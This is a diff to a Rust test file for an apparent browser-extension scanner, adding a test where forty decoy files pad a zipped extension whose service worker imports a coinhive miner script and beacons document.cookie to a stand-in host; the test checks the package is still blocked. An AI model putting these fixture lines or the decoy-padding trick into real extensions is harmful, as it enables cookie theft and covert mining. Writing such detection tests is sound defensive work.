@@ -179,6 +179,39 @@ fn a_malicious_fixture_is_blocked_automatically() {
 }
 
 #[test]
+fn a_malicious_package_beyond_the_finding_cap_is_blocked_automatically() {
+    // Forty one-rule decoy files sort before the miner script, so the report
+    // fills with harmless evidence first. The admission decision must still
+    // see the blocking combination in the last file.
+    let decoy = "addEventListener('keyup', () => {});";
+    let mut entries: Vec<(String, String)> = (0..40)
+        .map(|index| (format!("a{index:02}.js"), decoy.to_string()))
+        .collect();
+    entries.insert(
+        0,
+        (
+            "manifest.json".to_string(),
+            r#"{"manifest_version":3,"name":"Decoy","version":"1.0","background":{"service_worker":"sw.js"}}"#.to_string(),
+        ),
+    );
+    entries.push((
+        "sw.js".to_string(),
+        "importScripts('https://coinhive.com/lib/miner.js');\nnavigator.sendBeacon('https://collect.test', document.cookie);\n".to_string(),
+    ));
+    let borrowed: Vec<(&str, &str)> = entries
+        .iter()
+        .map(|(name, data)| (name.as_str(), data.as_str()))
+        .collect();
+    let dir = tempfile::tempdir().expect("temp");
+    let path = dir.path().join("decoy.zip");
+    std::fs::write(&path, zip(&borrowed)).expect("write");
+    let report = crate::inspect(&path, Source::Chrome).expect("inspects");
+    assert!(report.security.blocked);
+    assert_eq!(report.security.level, SecurityLevel::Blocked);
+    assert_eq!(report.compatibility.verdict, Verdict::Blocked);
+}
+
+#[test]
 fn a_missing_manifest_is_an_error_not_an_empty_report() {
     let dir = tempfile::tempdir().expect("temp");
     let path = dir.path().join("no-manifest.zip");
